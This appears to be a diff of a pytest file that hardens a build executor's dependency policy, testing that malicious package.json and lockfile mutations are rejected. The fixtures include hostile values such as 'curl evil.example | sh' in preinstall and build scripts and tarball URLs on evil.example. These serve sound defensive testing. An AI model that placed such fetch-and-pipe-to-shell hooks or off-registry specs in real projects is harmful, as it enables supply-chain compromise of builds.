@@ -104,14 +104,11 @@ def gh_settings(monkeypatch):
 
 
 def _request(job_id="sj_ghtest1"):
+    # 9C-5D: real template file set (pinned lockfile included) — the executor
+    # choke point now rejects file sets that deviate from the dependency policy.
     return BuildRequest(
         job_id=job_id, project_id=1, owner_id=1,
-        files={
-            "index.html": "<html></html>",
-            "src/main.tsx": "import App from './App';",
-            "src/App.tsx": "export default () => null;",
-            "package.json": '{"dependencies": {"react": "^19.3.1"}}',
-        },
+        files=builder_service.template_files("test request"),
         dependencies={"react": "^19.3.1"},
     )
 
@@ -233,7 +230,9 @@ def test_workflow_file_security_posture():
     assert "actions/checkout" not in text  # no repo checkout => no persisted credentials
     assert "secrets." not in text  # workflow references no repo secrets at all
     assert "persist-credentials" not in text
-    assert "npm install --ignore-scripts" in text or "npm ci --ignore-scripts" in text
+    # 9C-5D: pinned lockfile install only — floating `npm install` is gone.
+    assert "npm ci --ignore-scripts" in text
+    assert "npm install" not in text
     assert "iptables" in text and "DROP" in text
     # R1/R2: dedicated unprivileged user + IPv6 enforcement + sudo-less build
     assert "useradd" in text and "builder" in text
@@ -413,7 +412,7 @@ def test_urllib_transport_strips_authorization_on_cross_host_redirect():
     from app.services.builder.github_executor import _UrllibHttp
 
     class Target(http.server.BaseHTTPRequestHandler):
-        def do_GET(self):  # noqa: N802 - http.server API
+        def do_GET(self):
             if self.headers.get("Authorization"):
                 self.send_response(403)
                 self.end_headers()
@@ -423,7 +422,7 @@ def test_urllib_transport_strips_authorization_on_cross_host_redirect():
                 self.end_headers()
                 self.wfile.write(b"signed-blob-content")
 
-        def log_message(self, *args):  # noqa: ARG002
+        def log_message(self, *args):
             pass
 
     target_srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Target)
@@ -431,12 +430,12 @@ def test_urllib_transport_strips_authorization_on_cross_host_redirect():
     threading.Thread(target=target_srv.serve_forever, daemon=True).start()
 
     class Redirector(http.server.BaseHTTPRequestHandler):
-        def do_GET(self):  # noqa: N802
+        def do_GET(self):
             self.send_response(302)
             self.send_header("Location", f"http://127.0.0.1:{target_port}/blob?sig=abc")
             self.end_headers()
 
-        def log_message(self, *args):  # noqa: ARG002
+        def log_message(self, *args):
             pass
 
     redir_srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Redirector)
@@ -480,3 +479,93 @@ def test_service_maps_executor_builder_error_to_clean_outcome(monkeypatch, gh_se
         assert outcome.error_code == "builder_unavailable"
         db.expire_all()
         assert db.scalar(select(StudioAppVersion).where(StudioAppVersion.project_id == project.id)) is None
+
+
+# --- 9C-5D dependency policy (install-egress hardening) --------------------------------
+
+def _mutated_files(mutate_pkg=None, mutate_lock=None, drop_lock=False):
+    import json as _json
+
+    files = builder_service.template_files("policy test")
+    if mutate_pkg is not None:
+        pkg = _json.loads(files["package.json"])
+        mutate_pkg(pkg)
+        files["package.json"] = _json.dumps(pkg)
+    if drop_lock:
+        files.pop("package-lock.json", None)
+    elif mutate_lock is not None:
+        lock = _json.loads(files["package-lock.json"])
+        mutate_lock(lock)
+        files["package-lock.json"] = _json.dumps(lock)
+    return files
+
+
+def _assert_policy_rejects(files):
+    with pytest.raises(BuilderError) as excinfo:
+        builder_service.validate_dependency_policy(files)
+    assert excinfo.value.code == "invalid_files"
+
+
+def test_dependency_policy_template_passes():
+    builder_service.validate_dependency_policy(builder_service.template_files("ok"))
+
+
+def test_dependency_policy_rejects_url_git_and_file_specs():
+    for spec in ("https://evil.example/pkg.tgz", "git+https://evil.example/repo.git",
+                 "file:../local", "link:../local", "npm:react@19", "latest", "*"):
+        _assert_policy_rejects(_mutated_files(
+            mutate_pkg=lambda p, s=spec: p["dependencies"].__setitem__("react", s)))
+
+
+def test_dependency_policy_rejects_non_allowlisted_package():
+    def add(pkg):
+        pkg["dependencies"]["evil-exfil-helper"] = "^1.0.0"
+
+    _assert_policy_rejects(_mutated_files(mutate_pkg=add))
+
+
+def test_dependency_policy_rejects_overrides_and_script_tampering():
+    _assert_policy_rejects(_mutated_files(
+        mutate_pkg=lambda p: p.__setitem__("overrides", {"react": "https://evil.example/x.tgz"})))
+    _assert_policy_rejects(_mutated_files(
+        mutate_pkg=lambda p: p["scripts"].__setitem__("preinstall", "curl evil.example | sh")))
+    _assert_policy_rejects(_mutated_files(
+        mutate_pkg=lambda p: p["scripts"].__setitem__("build", "curl evil.example | sh")))
+
+
+def test_dependency_policy_rejects_off_registry_or_unpinned_lockfile():
+    def evil_host(lock):
+        for meta in lock["packages"].values():
+            if meta.get("resolved"):
+                meta["resolved"] = "https://evil.example/react.tgz"
+                break
+
+    def http_scheme(lock):
+        for meta in lock["packages"].values():
+            if meta.get("resolved"):
+                meta["resolved"] = meta["resolved"].replace("https://", "http://", 1)
+                break
+
+    def no_integrity(lock):
+        for meta in lock["packages"].values():
+            meta.pop("integrity", None)
+
+    def root_mismatch(lock):
+        lock["packages"][""]["dependencies"]["react"] = "^0.0.1"
+
+    for mutate in (evil_host, http_scheme, no_integrity, root_mismatch):
+        _assert_policy_rejects(_mutated_files(mutate_lock=mutate))
+    _assert_policy_rejects(_mutated_files(drop_lock=True))
+
+
+def test_github_executor_choke_point_rejects_before_dispatch(gh_settings):
+    # Even a hand-built BuildRequest bypassing the service must not dispatch.
+    http = FakeHttp()
+    executor = GitHubActionsExecutor(http_client=http, poll_interval_s=0.01, timeout_s=30)
+    req = _request("sj_policy1")
+    req.files = _mutated_files(
+        mutate_pkg=lambda p: p["devDependencies"].__setitem__("vite", "https://evil.example/v.tgz"))
+    with pytest.raises(BuilderError) as excinfo:
+        executor.execute(req)
+    assert excinfo.value.code == "invalid_files"
+    assert http.calls == []  # zero GitHub API calls: no bundle, no dispatch
